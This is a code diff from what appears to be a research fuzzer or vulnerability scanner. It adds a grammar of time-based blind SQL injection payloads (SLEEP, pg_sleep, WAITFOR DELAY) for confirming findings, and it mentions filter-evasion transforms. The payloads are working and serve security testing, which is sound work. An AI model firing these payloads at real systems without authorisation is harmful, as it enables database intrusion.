@@ -158,6 +158,31 @@ GRAMMARS = {
         ],
         "post": ["", "x", " "],
     },
+    # Time-based (blind) SQL injection: the payload asks the database to pause for
+    # SQLI_TIME_DELAY seconds (fitness.py), so a response that is that much slower
+    # than a benign one proves the injection even when the page shows no data or
+    # error. A SEPARATE key used ONLY by strict live confirmation (confirm_findings)
+    # -- never by the thesis experiments -- so the "sqli" grammar above is untouched
+    # (adding an element there would change every seeded search trajectory). The
+    # delay is written literally into each core (as the command-injection grammar
+    # does with `sleep 3`) so the proven payload is self-describing.
+    "sqli_time": {
+        "pre":  ["", "'", '"', ")", "')", '")', "'))", "1'", "1)", "admin'"],
+        "core": [
+            " OR SLEEP(3)",                      # MySQL / MariaDB, boolean context
+            " AND SLEEP(3)",
+            " OR SLEEP(3)=0",
+            " RLIKE SLEEP(3)",                   # MySQL
+            " UNION SELECT SLEEP(3)",
+            " UNION SELECT SLEEP(3),NULL",
+            " OR (SELECT 1 FROM pg_sleep(3))",   # PostgreSQL
+            " OR pg_sleep(3) IS NULL",
+            ";SELECT pg_sleep(3)",               # PostgreSQL, stacked
+            ";WAITFOR DELAY '0:0:3'",            # SQL Server, stacked
+            " OR 1=1;WAITFOR DELAY '0:0:3'",
+        ],
+        "post": ["", "-- ", "#", "-- -", ";", "/*"],
+    },
 }
 
 # Character-level transforms used for filter evasion.
